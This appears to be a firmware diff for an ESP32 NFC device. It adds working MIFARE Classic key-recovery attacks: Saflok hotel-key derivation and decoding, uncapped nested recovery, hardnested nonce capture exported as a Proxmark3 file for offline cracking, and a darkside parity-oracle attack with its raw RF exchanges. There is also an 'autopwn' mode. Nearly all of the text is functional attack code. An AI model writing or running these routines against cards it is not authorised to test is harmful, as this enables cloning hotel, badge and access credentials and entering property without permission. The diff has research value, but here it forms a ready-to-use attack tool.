+        memcpy(s_dump + 2 * RFAL_MF1_BLOCK_LEN, blk2, RFAL_MF1_BLOCK_LEN);
+        memcpy(s_dump + 3 * RFAL_MF1_BLOCK_LEN, kdf, NOCSIF_SAFLOK_KEY_LEN);   /* sector-0 trailer Key A */
+        if (s_dump_len < 64) { s_dump_len = 64; }
+    }
+    nfc_key_stage(0, NOCSIF_NFC_KEY_SLOT_A, kdf);             /* K2 auto-fold anchor (sector 0 Key A)  */
+    s_dump_recovered_mask |= 1ULL;                            /* sector 0 opened — the tap gap-fill skips it */
+
+    nocsif_saflok_decrypt(basic, in->saflok_decoded);
+    in->saflok_present     = true;
+    in->saflok_checksum_ok = nocsif_saflok_checksum_ok(in->saflok_decoded);
+
+    /* The generic dictionary dump can't open sector 0 (its Key A is UID-derived, not in any dictionary);
+     * the KDF auth above just did. Count it so a fully decoded Saflok doesn't still read "15/16" and
+     * offer a sector-key recovery that has nothing left to find. */
+    if (in->mf_sectors_total != 0 && in->mf_sectors_found < in->mf_sectors_total) {
+        in->mf_sectors_found++;
+    }
+
+    nocsif_saflok_t sf;                                       /* log concise identifiers only          */
+    nocsif_saflok_parse(in->saflok_decoded, &sf);
+    ESP_LOGW(TAG, "Saflok: decoded property=%u key-level=%u (%s) checksum=%s",
+             sf.property, sf.key_level, sf.key_level_name, in->saflok_checksum_ok ? "ok" : "BAD");
 }
 
 /* TL1 — nested-attack feasibility spike (bridge `test nested`). With a tag whose sector 0 and sector 1
@@ -1777,8 +2031,8 @@ static void classic_nested_probe(const rfalNfcDevice *dev, nocsif_nfc_info_t *in
     const uint8_t knownBlk = 0U;                         /* sector 0 */
     const uint8_t tgtBlk   = 4U;                         /* sector 1 */
     uint8_t knownKey[RFAL_MF1_KEY_LEN], tgtKey[RFAL_MF1_KEY_LEN];
-    bool haveKnown = classic_find_key(dev, &authDev, knownBlk, RFAL_MF1_AUTH_KEY_A, NULL, 0, knownKey);
-    bool haveTgt   = classic_find_key(dev, &authDev, tgtBlk,   RFAL_MF1_AUTH_KEY_A, NULL, 0, tgtKey);
+    bool haveKnown = classic_find_key(dev, &authDev, knownBlk, RFAL_MF1_AUTH_KEY_A, NULL, 0, knownKey, false);
+    bool haveTgt   = classic_find_key(dev, &authDev, tgtBlk,   RFAL_MF1_AUTH_KEY_A, NULL, 0, tgtKey, false);
 
     ESP_LOGW(TAG, "==== NFC NESTED PROBE (TL1 feasibility) ====");
     ESP_LOGW(TAG, "  UID32=%08X  sector0 key %s  sector1 key %s",
@@ -1868,6 +2122,8 @@ static void nested_finish(const char *v, int st)
     snprintf(s_nested.verdict, sizeof s_nested.verdict, "%s", v);
     s_nested_state = st;
     publish_readout(v);
+    if (s_nested_detect_fired && !s_autopwn_active) { nfc_recovery_feedback(true); }  /* #4 run ended */
+    s_nested_detect_fired = false;
 }
 
 /* TL3 / TL4 — on-watch nested / static-nested recovery. Anchored on a dictionary-known sector, drive the
@@ -1885,6 +2141,7 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
     s_nested.anchor_sector     = -1;
     s_nested.static_nonce      = false;
     s_nested.predictable       = false;
+    s_nested.no_card           = false;   /* a Classic is engaged for this run (not the no-card wait) */
     memset(s_nested.key, 0, sizeof s_nested.key);
 
     if (s_mf1 == NULL) { nested_finish("NFC engine unavailable.", (int)NOCSIF_NFC_NESTED_NOCARD); return; }
@@ -1899,6 +2156,10 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
         nested_finish("Nested recovery: bad UID.", (int)NOCSIF_NFC_NESTED_NOCARD); return;
     }
     s_nfc->rfalNfcaPollerInitialize();                   /* poll mode for the per-trial re-selects */
+
+    /* #4 — a card is on the reader and a standalone nested run is starting: buzz (detect). The matching
+     * complete buzz fires from nested_finish / the normal end. Suppressed when autopwn owns the run. */
+    if (!s_autopwn_active) { s_nested_detect_fired = true; nfc_recovery_feedback(false); }
 
     uint8_t numSectors = (in->mem_bytes >= 4096) ? 40 : (in->mem_bytes <= 320) ? 5 : 16;
     s_nested.sectors_total = numSectors;
@@ -1917,10 +2178,10 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
     for (uint8_t sec = 0; sec < numSectors; sec++) {
         int16_t fb = RfalMf1Class::sectorFirstBlock(sec);
         if (fb < 0) { continue; }
-        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_A, NULL, 0, anchorKeyBuf)) {
+        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_A, NULL, 0, anchorKeyBuf, false)) {
             anchorSec = sec; anchorKey = anchorKeyBuf; anchorBlk = (uint8_t)fb; anchorCmd = RFAL_MF1_AUTH_KEY_A; break;
         }
-        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_B, NULL, 0, anchorKeyBuf)) {
+        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_B, NULL, 0, anchorKeyBuf, false)) {
             anchorSec = sec; anchorKey = anchorKeyBuf; anchorBlk = (uint8_t)fb; anchorCmd = RFAL_MF1_AUTH_KEY_B; break;
         }
     }
@@ -1986,17 +2247,25 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
         return;
     }
 
-    /* 4) Recover the sectors the dictionary missed (bounded: key cap + wall budget; each solve is secs). */
-    const int     MAXKEYS   = 3;
-    const int64_t BUDGET_US = 16000000;        /* ~16 s of solving per run; re-run for more sectors */
+    /* 4) Recover every sector the dictionary missed. #6 — the old 3-key / 16 s functional caps are gone:
+     * the run now works through all missed sectors and "finishes when done", cooperatively (release the
+     * SD/SPI3 lock between sectors + around the multi-second solve so it never starves SD or trips the
+     * WDT), with s_nested.sectors_recovered driving the readout. BACKSTOP_US stays only as a last-resort
+     * guard against a wedged card (not a functional cap — all sectors of a 4K card fit well inside it). */
+    const int64_t BACKSTOP_US = 300000000;     /* 5 min wedged-card guard; the card is hand-held anyway */
     int64_t  t_start  = esp_timer_get_time();
     int      recovered = 0;
-    for (uint8_t sec = 0; sec < numSectors && recovered < MAXKEYS; sec++) {
+    for (uint8_t sec = 0; sec < numSectors; sec++) {
         if ((int)sec == anchorSec) { continue; }
         int16_t fb = RfalMf1Class::sectorFirstBlock(sec);
         if (fb < 0) { continue; }
-        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_A, NULL, 0, NULL)) { continue; }
-        if (esp_timer_get_time() - t_start > BUDGET_US) { break; }
+        if (classic_find_key(dev, &authDev, (uint8_t)fb, RFAL_MF1_AUTH_KEY_A, NULL, 0, NULL, false)) { continue; }
+        if (esp_timer_get_time() - t_start > BACKSTOP_US) { break; }
+        /* #6 cooperative yield between target sectors: let other tasks' SD I/O run + feed the WDT. The
+         * next trial re-selects with a fresh field power-cycle, so dropping the lock here is harmless. */
+        nocsif_sdcard_unlock();
+        vTaskDelay(pdMS_TO_TICKS(2));
+        while (!nocsif_sdcard_lock(1000)) { /* the caller expects the lock held on return */ }
 
         /* Collect DISTINCT nested nonces for this target (predict each plaintext from its anchor nonce). */
         nocsif_nested_nonce_t nn[NOCSIF_NESTED_MAX_NONCES];
@@ -2020,7 +2289,12 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
 
         publish_readout("Nested: solving a sector key\xE2\x80\xA6");
         uint8_t key[6] = {0};
+        /* #6 — the solve is multi-second pure PSRAM compute (no RF, no SD), so release the shared lock
+         * across it: that is the biggest single SD-starvation window in a nested run. Re-take the lock
+         * BEFORE any further RF or any return, since do_read unlocks on return expecting it held. */
+        nocsif_sdcard_unlock();
         nocsif_mfkey_result_t r = nocsif_nested_solve(uid, nn, nn_count, key, solve_progress_cb, NULL);
+        while (!nocsif_sdcard_lock(1000)) { /* the caller expects the lock held on return */ }
         if (r == NOCSIF_MFKEY_NO_MEMORY) {
             nested_finish("Nested: low memory for the solver \xC2\xB7 free some + retry.",
                           (int)NOCSIF_NFC_NESTED_NOMEM);
@@ -2048,9 +2322,131 @@ static void classic_nested_recover(const rfalNfcDevice *dev, nocsif_nfc_info_t *
     } else {
         snprintf(s_nested.verdict, sizeof s_nested.verdict, "Nested: no new key recovered this run.");
     }
+    if (recovered > 0 && in->mf_sectors_total != 0) {   /* #3 — reflect the new keys on the read card's tally */
+        uint32_t f = (uint32_t)in->mf_sectors_found + (uint32_t)recovered;
+        in->mf_sectors_found = (uint8_t)(f > in->mf_sectors_total ? in->mf_sectors_total : f);
+    }
     s_nested_state = (int)NOCSIF_NFC_NESTED_DONE;
     publish_readout(s_nested.verdict);
+    if (s_nested_detect_fired && !s_autopwn_active) { nfc_recovery_feedback(true); }  /* #4 run complete */
+    s_nested_detect_fired = false;
     ESP_LOGW(TAG, "  ---- recovered %d new key(s) ----", recovered);
+    ESP_LOGW(TAG, "========================================");
+}
+
+/* TL5 — hardnested nonce COLLECTION. Reuses the same encrypted nested-auth RF path as
+ * classic_nested_recover (authenticate() to a KNOWN anchor block -> authenticateNested() to the hardened
+ * target block), but captures the target's RAW encrypted nonce + parity bits ONLY — no plaintext
+ * prediction, no PRNG-distance calibration, no solve. That is why it works on a hardened card: the
+ * ciphertext-only hardnested solve runs OFF-WATCH (PC / Proxmark3). Nonces stream into s_hardnested,
+ * which serializes them into a byte-for-byte Proxmark3 nonce file (nfc_hardnested_collect.c). NO CRYPTO1
+ * math here. Bounded by the requested count AND a wall budget; feeds the task-WDT every 32 nonces. */
+static void classic_hardnested_collect(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    (void)in;
+    if (s_mf1 == NULL) {
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_ERR;
+        publish_readout("Hardnested: NFC engine unavailable.");
+        return;
+    }
+    if (dev->nfcid == NULL || dev->nfcidLen < 4U) {
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOCARD;
+        publish_readout("Hardnested: needs a card UID.");
+        return;
+    }
+    rfalNfcDevice authDev = *dev;                        /* last 4 UID bytes key the CRYPTO1 keystream */
+    authDev.nfcid    = dev->nfcid + (dev->nfcidLen - 4U);
+    authDev.nfcidLen = 4U;
+    uint32_t uid = 0U;
+    if (!RfalMf1Class::getUid32(&authDev, &uid)) {
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOCARD;
+        publish_readout("Hardnested: bad UID.");
+        return;
+    }
+    s_nfc->rfalNfcaPollerInitialize();                   /* poll mode for the per-trial re-selects */
+
+    /* Fail fast: the supplied known key must actually open the anchor block (else every nested auth
+     * below is encrypted under the wrong session and the capture is worthless). */
+    {
+        if (!nfca_fresh_select(dev)) {
+            s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOCARD;
+            publish_readout("Hardnested: lost the card at select.");
+            return;
+        }
+        rfalMf1CryptoState st;
+        if (s_mf1->authenticate(&st, &authDev, s_hn_anchor_block, s_hn_anchor_key, s_hn_anchor_cmd) != ERR_NONE) {
+            s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOKEY;
+            publish_readout("Hardnested: the known key did not open the anchor block.");
+            ESP_LOGW(TAG, "  hardnested: anchor auth FAILED (blk %u key %c)",
+                     s_hn_anchor_block, s_hn_anchor_cmd == RFAL_MF1_AUTH_KEY_B ? 'B' : 'A');
+            return;
+        }
+    }
+
+    const uint8_t trgKeyType = (uint8_t)(s_hn_trg_cmd == RFAL_MF1_AUTH_KEY_B ? 1U : 0U);
+    if (!nocsif_hardnested_init(&s_hardnested, uid, s_hn_trg_block, trgKeyType, s_hn_count)) {
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOMEM;
+        publish_readout("Hardnested: out of memory for the nonce buffer.");
+        return;
+    }
+    const uint32_t want = s_hardnested.target;           /* init() rounded to even + clamped */
+
+    ESP_LOGW(TAG, "==== NFC HARDNESTED COLLECT (TL5) ====  UID32=%08X  anchor blk %u key %c -> target blk %u key %c  want %u nonces",
+             (unsigned)uid, s_hn_anchor_block, s_hn_anchor_cmd == RFAL_MF1_AUTH_KEY_B ? 'B' : 'A',
+             s_hn_trg_block, s_hn_trg_cmd == RFAL_MF1_AUTH_KEY_B ? 'B' : 'A', (unsigned)want);
+    publish_readout("Hardnested: collecting nonces\xE2\x80\xA6");
+
+    const int64_t BUDGET_US = 180LL * 1000000;           /* 3-minute hard wall; count is the usual stop */
+    const int64_t t_start   = esp_timer_get_time();
+    uint32_t got = 0U, attempts = 0U, fails = 0U;
+    while (got < want) {
+        if (esp_timer_get_time() - t_start > BUDGET_US) {
+            ESP_LOGW(TAG, "  hardnested: wall budget hit at %u nonces", (unsigned)got);
+            break;
+        }
+        attempts++;
+        if (!nfca_fresh_select(dev)) {
+            fails++;
+            if (got == 0U && fails > 64U) { break; }     /* card never came back — give up */
+            vTaskDelay(1);
+            continue;
+        }
+        rfalMf1CryptoState sess;
+        if (s_mf1->authenticate(&sess, &authDev, s_hn_anchor_block, s_hn_anchor_key, s_hn_anchor_cmd) != ERR_NONE) {
+            fails++;
+            continue;
+        }
+        uint32_t enc = 0U; uint8_t par[4] = {0};
+        if (s_mf1->authenticateNested(&sess, s_hn_trg_block, s_hn_trg_cmd, &enc, par) != ERR_NONE) {
+            fails++;
+            continue;
+        }
+        got = nocsif_hardnested_add(&s_hardnested, enc, par);
+        s_hardnested_collected = got;
+        if ((got & 0x1FU) == 0U) {                       /* feed the WDT + show life every 32 nonces */
+            vTaskDelay(1);
+            char m[48];
+            snprintf(m, sizeof m, "Hardnested: %u/%u nonces\xE2\x80\xA6", (unsigned)got, (unsigned)want);
+            publish_readout(m);
+        }
+    }
+
+    size_t flen = 0;
+    nocsif_hardnested_blob(&s_hardnested, &flen);
+    if (got < 2U) {
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_ERR;
+        publish_readout("Hardnested: captured no nonces (coupling / wrong target?).");
+        ESP_LOGW(TAG, "  hardnested: 0 usable nonces (attempts=%u fails=%u)", (unsigned)attempts, (unsigned)fails);
+        return;
+    }
+    s_hardnested_collected = got;
+    s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_DONE;
+    char m[80];
+    snprintf(m, sizeof m, "Hardnested: %u nonces ready (%u B) \xC2\xB7 fetch + crack off-watch.",
+             (unsigned)got, (unsigned)flen);
+    publish_readout(m);
+    ESP_LOGW(TAG, "  hardnested: DONE %u nonces, file %u bytes (attempts=%u fails=%u)",
+             (unsigned)got, (unsigned)flen, (unsigned)attempts, (unsigned)fails);
     ESP_LOGW(TAG, "========================================");
 }
 
@@ -2059,13 +2455,338 @@ static void classic_nested_selftest(void)
 {
     s_nested_state = (int)NOCSIF_NFC_NESTED_RUNNING;
     publish_readout("nested self-test\xE2\x80\xA6");
-    bool ok = nocsif_nested_selftest();
+    bool ok = nocsif_nested_selftest(solve_progress_cb, NULL);
     s_nested.sectors_recovered = 0;
     s_nested.last_sector       = -1;
     snprintf(s_nested.verdict, sizeof s_nested.verdict, "nested self-test: %s", ok ? "PASS" : "FAIL");
     s_nested_state = (int)NOCSIF_NFC_NESTED_DONE;
     publish_readout(s_nested.verdict);
     ESP_LOGW(TAG, "nested known-answer self-test: %s", ok ? "PASS" : "FAIL");
+}
+
+/* ---------- TL16 — darkside: card-only MIFARE Classic key recovery -------------------------
+ *
+ * When no dictionary key opens ANY sector, the darkside attack recovers a first key from zero
+ * knowledge on a weak-PRNG card.  It exploits the parity oracle in the CRYPTO1 auth handshake:
+ * send {nr}{ar} with zero parity, the card's encrypted NACK (or silence) leaks partial
+ * keystream bits.  After 8 parity variants (varying bits [7:5] of nr), the lfsr_common_prefix
+ * solver in nfc_darkside.c searches the constrained LFSR state space and rolls back to a key.
+ *
+ * RF protocol per sample:
+ *   1) power-cycle (field off, on, WUPA + SELECT)
+ *   2) AUTH command for block 0 key A -> card sends plaintext nt
+ *   3) {nr}{ar} packed with zero parity -> card: 4-bit encrypted NACK or silence
+ *   4) record nt, nr, ar, par=0, ks (encrypted NACK), got_nack
+ *
+ * Returns true if a key was recovered (copied to key_out, auth_cmd_out).  The caller learns it
+ * into the dictionary so nested can proceed with an anchor.  Bounded at MAX_SETS x 8 field
+ * cycles (~2 s wall) + solver (~1 s PSRAM). */
+
+static void darkside_pack_nrar(const uint8_t data[8], const uint8_t par[8], uint8_t packed[9])
+{
+    memset(packed, 0, 9);
+    uint16_t bi = 0;
+    for (int i = 0; i < 8; i++) {
+        for (int b = 0; b < 8; b++) {
+            if ((data[i] >> b) & 1)
+                packed[bi / 8] |= (uint8_t)(1U << (bi % 8));
+            bi++;
+        }
+        if (par[i])
+            packed[bi / 8] |= (uint8_t)(1U << (bi % 8));
+        bi++;
+    }
+}
+
+static uint32_t darkside_unpack_nt(const uint8_t packed[5])
+{
+    uint8_t d[4] = {0};
+    uint16_t bi = 0;
+    for (int i = 0; i < 4; i++) {
+        for (int b = 0; b < 8; b++) {
+            d[i] |= (uint8_t)(((packed[bi / 8] >> (bi % 8)) & 1) << b);
+            bi++;
+        }
+        bi++;
+    }
+    return ((uint32_t)d[0] << 24) | ((uint32_t)d[1] << 16) | ((uint32_t)d[2] << 8) | d[3];
+}
+
+/* Darkside RF callback context: one fresh-select + AUTH(->nt) + {nr}{ar}@par exchange per call.
+ * The collector (nfc_darkside.c) drives this; keeping the RF here and the search logic there lets
+ * the exact shipped acquisition loop be host-tested against a simulated card. */
+struct darkside_rf_ctx {
+    const rfalNfcDevice *dev;
+    rfalNfcDevice        authDev;   /* dev narrowed to the 4-byte UID for authenticate() */
+    uint8_t              authCmd;
+    uint8_t              blockNo;
+};
+
+/* Robust field power-cycle + re-select for the darkside loop. The shared nfca_fresh_select (6 ms off,
+ * one WUPA right after GT) is enough for the dump/nested paths, but some MIFARE Classic clones are slow
+ * to bring their analog front-end back after a COLD power-down and are not ready for WUPA the instant
+ * rfalFieldOnAndStartGT() reports the guard time met — so the very first darkside probe select drops the
+ * card even though a warm read (no power-cycle) sees it fine. Fix: a longer off dwell, a short settle
+ * after field-on, and a few retries. The field STILL fully power-cycles each attempt (the weak-PRNG
+ * nonce re-seed darkside depends on), and the extra delays are deterministic so the tag nonce stays
+ * repeatable (the collector's stability probe still gates it). Logs only on total failure (rare once it
+ * selects), reporting which step failed, so a stubborn card is diagnosable without per-send spam. */
+#define DS_SELECT_TRIES   5     /* re-select attempts after a cold power-cycle                         */
+#define DS_FIELD_OFF_MS   8     /* field-off dwell: card fully powers down + PRNG re-seeds             */
+#define DS_SETTLE_MS      5     /* settle after field-on+GT before WUPA (slow clone analog front-end)  */
+
+static bool darkside_fresh_select(const rfalNfcDevice *dev)
+{
+    if (s_reader == NULL) { return false; }
+    int fon_fail = 0, sel_fail = 0;
+    for (int t = 0; t < DS_SELECT_TRIES; t++) {
+        s_reader->rfalFieldOff();
+        vTaskDelay(pdMS_TO_TICKS(DS_FIELD_OFF_MS));
+        if (s_reader->rfalFieldOnAndStartGT() != ERR_NONE) { fon_fail++; continue; }
+        vTaskDelay(pdMS_TO_TICKS(DS_SETTLE_MS));
+        if (nfca_reselect(dev)) { return true; }        /* card re-powered + WUPA/SELECT ok */
+        sel_fail++;
+    }
+    ESP_LOGW(TAG, "  darkside: re-select FAILED after %d tries (field-on fail=%d, WUPA/SELECT fail=%d)",
+             DS_SELECT_TRIES, fon_fail, sel_fail);
+    return false;
+}
+
+static bool darkside_rf_send(void *vctx, uint32_t nr, uint32_t ar, uint8_t par,
+                             uint32_t *nt_out, bool *nack_out, uint8_t *ks_out)
+{
+    darkside_rf_ctx *ctx = (darkside_rf_ctx *)vctx;
+
+    /* Same flags/fwt as rfal_mf1 authenticate(): AUTH carries auto parity; the encrypted {nr}{ar}
+     * is manual parity (PAR_TX_NONE) — byte-aligned 72-bit, the proven-OK reader-side case. */
+    static constexpr uint32_t kFlagsAuth =
+        (uint32_t)RFAL_TXRX_FLAGS_CRC_TX_AUTO  | (uint32_t)RFAL_TXRX_FLAGS_CRC_RX_KEEP  |
+        (uint32_t)RFAL_TXRX_FLAGS_NFCIP1_OFF   | (uint32_t)RFAL_TXRX_FLAGS_AGC_ON       |
+        (uint32_t)RFAL_TXRX_FLAGS_PAR_RX_KEEP  | (uint32_t)RFAL_TXRX_FLAGS_PAR_TX_AUTO  |
+        (uint32_t)RFAL_TXRX_FLAGS_NFCV_FLAG_AUTO;
+    static constexpr uint32_t kFlagsEnc =
+        (uint32_t)RFAL_TXRX_FLAGS_CRC_TX_MANUAL | (uint32_t)RFAL_TXRX_FLAGS_CRC_RX_KEEP |
+        (uint32_t)RFAL_TXRX_FLAGS_NFCIP1_OFF    | (uint32_t)RFAL_TXRX_FLAGS_AGC_ON      |
+        (uint32_t)RFAL_TXRX_FLAGS_PAR_RX_KEEP   | (uint32_t)RFAL_TXRX_FLAGS_PAR_TX_NONE |
+        (uint32_t)RFAL_TXRX_FLAGS_NFCV_FLAG_AUTO;
+    static constexpr uint32_t kFwt = rfalConvMsTo1fc(20U);
+
+    /* Power-cycle the field so a weak/static PRNG re-seeds the SAME nonce, then WUPA + SELECT.
+     * Robust variant (retries + settle): some clones wake slowly after a cold power-down. */
+    if (!darkside_fresh_select(ctx->dev)) return false;
+
+    /* AUTH -> plaintext tag nonce nt (4 bytes + parity = 36 packed bits = 5 bytes). Give the just-
+     * selected card a brief moment before the raw AUTH (a slow clone may not be ready the instant
+     * SELECT returns), and surface the exact failure if it still won't hand over a nonce. */
+    vTaskDelay(pdMS_TO_TICKS(2));
+    uint8_t  authReq[2] = { ctx->authCmd, ctx->blockNo };
+    uint8_t  rxNt[5]    = {0};
+    uint16_t actLen     = 0;
+    ReturnCode rc = s_reader->rfalTransceiveBlockingTxRx(
+        authReq, 2, rxNt, 5, &actLen, kFlagsAuth, kFwt);
+    if ((rc != ERR_NONE && rc != ERR_INCOMPLETE_BYTE) || actLen < 4) {
+        ESP_LOGW(TAG, "  darkside: re-select OK but AUTH(cmd 0x%02X blk %u) got no nonce (rc=%d actLen=%u)",
+                 (unsigned)ctx->authCmd, (unsigned)ctx->blockNo, (int)rc, (unsigned)actLen);
+        return false;
+    }
+    *nt_out = darkside_unpack_nt(rxNt);
+
+    /* {nr}{ar} (8 bytes, MSB-first) with the 8 chosen parity bits -> 4-bit encrypted NACK / silence. */
+    uint8_t data[8] = {
+        (uint8_t)(nr >> 24), (uint8_t)(nr >> 16), (uint8_t)(nr >> 8), (uint8_t)nr,
+        (uint8_t)(ar >> 24), (uint8_t)(ar >> 16), (uint8_t)(ar >> 8), (uint8_t)ar,
+    };
+    uint8_t parr[8];
+    for (int i = 0; i < 8; i++) parr[i] = (uint8_t)((par >> i) & 1U);   /* bit i -> byte i parity */
+    uint8_t packed[9];
+    darkside_pack_nrar(data, parr, packed);
+
+    uint8_t  rxNack[2] = {0};
+    uint16_t nackLen   = 0;
+    rc = s_reader->rfalTransceiveBlockingTxRx(packed, 9, rxNack, 2, &nackLen, kFlagsEnc, kFwt);
+    if (nackLen >= 1 && (rc == ERR_NONE || rc == ERR_INCOMPLETE_BYTE)) {
+        *nack_out = true;  *ks_out = (uint8_t)(rxNack[0] & 0x0F);
+    } else {
+        *nack_out = false; *ks_out = 0;
+    }
+    return true;
+}
+
+/* Why darkside stopped — so the caller can report a specific, PM3-style verdict instead of a vague
+ * "no key". Mirrors the distinctions `hf mf darkside` makes: a hardened PRNG, a weak PRNG that leaks
+ * no parity oracle (not vulnerable), a partial/flaky capture, or an actual solve. */
+typedef enum {
+    DS_VERDICT_SOLVED = 0,   /* key recovered + verified on-card                                    */
+    DS_VERDICT_HARD_PRNG,    /* tag nonce won't settle across power-cycles -> hardened PRNG         */
+    DS_VERDICT_NO_LEAK,      /* weak/stable nonce but card never NACKed -> no parity oracle (immune) */
+    DS_VERDICT_PARTIAL,      /* some NACKs but never a full 8-variant set -> inconclusive/flaky      */
+    DS_VERDICT_SOLVE_FAIL,   /* full NACK set captured but solver/verify didn't converge            */
+    DS_VERDICT_LINK_LOST,    /* lost the card before any set could be attempted                     */
+} ds_verdict_t;
+
+static bool classic_darkside(const rfalNfcDevice *dev, uint8_t key_out[6], uint8_t *auth_cmd_out,
+                             ds_verdict_t *verdict_out)
+{
+    if (verdict_out) *verdict_out = DS_VERDICT_LINK_LOST;
+    if (s_mf1 == NULL || s_reader == NULL || dev->nfcid == NULL || dev->nfcidLen < 4U) return false;
+
+    darkside_rf_ctx ctx;
+    ctx.dev              = dev;
+    ctx.authDev          = *dev;
+    ctx.authDev.nfcid    = dev->nfcid + (dev->nfcidLen - 4U);
+    ctx.authDev.nfcidLen = 4U;
+    ctx.authCmd          = RFAL_MF1_AUTH_KEY_A;
+    ctx.blockNo          = 0;
+
+    uint32_t uid = 0;
+    for (int i = 0; i < 4; i++)
+        uid = (uid << 8) | ctx.authDev.nfcid[i];
+
+    nocsif_darkside_collection_t *col = (nocsif_darkside_collection_t *)
+        heap_caps_calloc(1, sizeof(nocsif_darkside_collection_t), MALLOC_CAP_SPIRAM);
+    if (!col) { publish_readout("Darkside: out of memory."); return false; }
+
+    ds_verdict_t verdict = DS_VERDICT_LINK_LOST;   /* default: nothing got attempted             */
+    int  best_nacks = 0;                           /* most NACKs any one set leaked (for PARTIAL) */
+    bool solved     = false;
+
+    for (int round = 0; round < 2 && !solved; round++) {
+        publish_readout("Darkside: probing the card nonce\xE2\x80\xA6");
+        nocsif_darkside_result_t cr = nocsif_darkside_collect(
+            uid, ctx.blockNo, ctx.authCmd, darkside_rf_send, &ctx, col, NULL, NULL);
+
+        if (cr == NOCSIF_DARKSIDE_HARD_PRNG) {
+            verdict = DS_VERDICT_HARD_PRNG;
+            ESP_LOGW(TAG, "  darkside: nonce won't settle -> hardened PRNG (not darkside-vulnerable)");
+            break;
+        }
+
+        /* How much of the parity oracle did the card actually leak? col holds every set attempted. */
+        int maxn = 0;
+        for (int i = 0; i < col->n_sets; i++)
+            if (col->sets[i].n_nacks > maxn) maxn = col->sets[i].n_nacks;
+        if (maxn > best_nacks) best_nacks = maxn;
+
+        if (cr != NOCSIF_DARKSIDE_OK) {
+            if (col->n_sets == 0) {                 /* card dropped during the nonce probe          */
+                verdict = DS_VERDICT_LINK_LOST;
+                ESP_LOGW(TAG, "  darkside: lost the card during the nonce probe (round %d)", round);
+                break;
+            }
+            if (maxn == 0) {
+                /* Weak/stable nonce (NOT hardened) yet 0 parity NACKs over a full variant-0 sweep. Either
+                 * the card has no usable parity oracle (the PM3 "16-bit PRNG, unexpected behaviour" case —
+                 * NOT darkside-vulnerable) or it slipped off the antenna mid-sweep. Disambiguate with a
+                 * fresh select: still present -> genuinely no oracle; gone -> we lost the link. Terminal. */
+                if (nfca_fresh_select(dev)) {
+                    verdict = DS_VERDICT_NO_LEAK;
+                    ESP_LOGW(TAG, "  darkside: weak PRNG but 0 parity NACKs over a full sweep -> no oracle (not vulnerable)");
+                } else {
+                    verdict = DS_VERDICT_LINK_LOST;
+                    ESP_LOGW(TAG, "  darkside: 0 NACKs and card no longer present -> link lost mid-sweep");
+                }
+                break;
+            }
+            verdict = DS_VERDICT_PARTIAL;           /* leaked some, never a full set -> inconclusive */
+            ESP_LOGW(TAG, "  darkside: partial NACK set (best %d/%d) -> re-collecting (round %d)",
+                     best_nacks, NOCSIF_DARKSIDE_VARIANTS, round);
+            continue;
+        }
+
+        for (int i = 0; i < col->n_sets; i++)
+            ESP_LOGW(TAG, "  darkside: set %d collected (%d nacks)", i, col->sets[i].n_nacks);
+
+        publish_readout("Darkside: solving\xE2\x80\xA6");
+        nocsif_darkside_result_t res = nocsif_darkside_solve(col, key_out, NULL, NULL);
+        if (res != NOCSIF_DARKSIDE_OK) {
+            verdict = DS_VERDICT_SOLVE_FAIL;
+            ESP_LOGW(TAG, "  darkside: solver %d, re-collecting", (int)res);
+            continue;
+        }
+
+        verdict = DS_VERDICT_SOLVE_FAIL;   /* have a candidate key; upgrade to SOLVED only once verified */
+        /* Forward-verify the recovered key against the real card before trusting it. */
+        if (nfca_fresh_select(dev)) {
+            rfalMf1CryptoState st;
+            if (s_mf1->authenticate(&st, &ctx.authDev, ctx.blockNo, key_out, ctx.authCmd) == ERR_NONE) {
+                ESP_LOGW(TAG, "  darkside: key VERIFIED %02X%02X%02X%02X%02X%02X",
+                         key_out[0], key_out[1], key_out[2], key_out[3], key_out[4], key_out[5]);
+                *auth_cmd_out = ctx.authCmd;
+                verdict = DS_VERDICT_SOLVED;
+                solved  = true;
+            } else {
+                ESP_LOGW(TAG, "  darkside: solved key failed on-card verify, re-collecting");
+            }
+        }
+    }
+
+    if (verdict_out) *verdict_out = verdict;
+    heap_caps_free(col);
+    return solved;
+}
+
+/* Direct darkside (bridge `test darkside`): fire the TL16 parity-oracle recovery STRAIGHT at the
+ * presented MIFARE Classic, skipping autopwn's big-dictionary grind so the attack itself can be
+ * exercised and iterated quickly on-card. On success the recovered key is learned into the dictionary
+ * so a following read/autopwn opens the card. Runs on the worker inside identify_and_read under the SD
+ * lock — the same context as classic_autopwn's phase 1.5. */
+static void classic_darkside_run(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    (void)in;
+    if (s_mf1 == NULL || dev->nfcid == NULL || dev->nfcidLen < 4U) {
+        publish_status("err");
+        publish_readout("Darkside needs a MIFARE Classic UID.");
+        return;
+    }
+
+    ESP_LOGW(TAG, "==== NFC DARKSIDE (TL16, direct) ====  UID %u-byte", (unsigned)dev->nfcidLen);
+    s_autopwn_active = true;                 /* one detect buzz now, one long buzz at the end */
+    nfc_recovery_feedback(false);
+
+    uint8_t dsKey[6] = {0};
+    uint8_t dsCmd    = RFAL_MF1_AUTH_KEY_A;
+    ds_verdict_t verdict = DS_VERDICT_LINK_LOST;
